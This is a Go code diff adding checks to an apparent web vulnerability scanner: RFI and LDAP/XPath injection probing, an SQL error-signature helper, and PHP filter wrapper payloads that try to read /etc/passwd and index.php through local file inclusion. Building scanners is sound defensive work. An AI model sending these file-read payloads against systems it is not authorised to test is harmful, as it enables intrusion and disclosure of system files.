@@ -135,6 +135,8 @@ func (w *WebVuln) Collect(ctx context.Context, in graph.Entity, sink sources.Sin
 	}
 	self := sink.Entity(graph.TypeURL, in.Key, in.Key)
 	w.analyzeJWTs(ctx, baseBody, sink, self)
+	w.checkDeserializationMarkers(in.Key, baseBody, sink, self)
+	w.checkExcessiveDataExposure(in.Key, baseType, baseBody, baseStatus, sink, self)
 	if baseStatus >= 200 && baseStatus < 300 {
 		w.checkJWTTamper(ctx, u, baseBody, baseStatus, sink, self)
 	}
@@ -260,6 +262,21 @@ func (w *WebVuln) Collect(ctx context.Context, in graph.Entity, sink sources.Sin
 			}
 		}
 	}
+	for _, name := range names {
+		if rfiParams[strings.ToLower(name)] && w.checkRFI(ctx, u, name, sink, self) {
+			break
+		}
+	}
+	ldapTried := 0
+	for _, name := range names {
+		if ldapTried >= 2 {
+			break
+		}
+		ldapTried++
+		if w.checkLDAPXPath(ctx, u, name, sink, self) {
+			break
+		}
+	}
 	return nil
 }
 
@@ -314,6 +331,18 @@ func withParam(u *url.URL, name, value string) string {
 
 func isHTML(contentType string) bool {
 	return strings.Contains(contentType, "html") || strings.Contains(contentType, "xhtml")
+}
+
+// SQLiErrorSignature returns the first database error signature found in a
+// response body, so verifiers and other packages can reuse the same list.
+func SQLiErrorSignature(body []byte) string {
+	lower := strings.ToLower(string(body))
+	for _, sig := range sqliErrors {
+		if strings.Contains(lower, sig) {
+			return sig
+		}
+	}
+	return ""
 }
 
 func (w *WebVuln) checkXSS(ctx context.Context, u *url.URL, name string, baseBody []byte, baseType string, sink sources.Sink, self graph.Ref) bool {
@@ -423,6 +452,24 @@ func (w *WebVuln) checkTraversal(ctx context.Context, u *url.URL, name string, s
 					"curl -sSk '"+probeURL+"'", 0.85)
 				return true
 			}
+		}
+	}
+	// PHP filter wrapper: a base64-encoded PHP source or passwd file confirms LFI
+	// even when traversal path signatures are filtered.
+	for _, payload := range []string{
+		"php://filter/convert.base64-encode/resource=index.php",
+		"php://filter/convert.base64-encode/resource=/etc/passwd",
+	} {
+		body, status, _, ok := w.get(ctx, withParam(u, name, payload))
+		if !ok || status >= 500 || status == 0 {
+			continue
+		}
+		if strings.Contains(string(body), "PD9waHA") || strings.Contains(string(body), "cm9vdDp4OjA6MD") {
+			probeURL := withParam(u, name, payload)
+			recordWebFinding(sink, self, "high path-traversal "+name, "path_traversal",
+				"PHP filter wrapper returned base64-encoded file content",
+				"curl -sSk '"+probeURL+"'", 0.85)
+			return true
 		}
 	}
 	return false
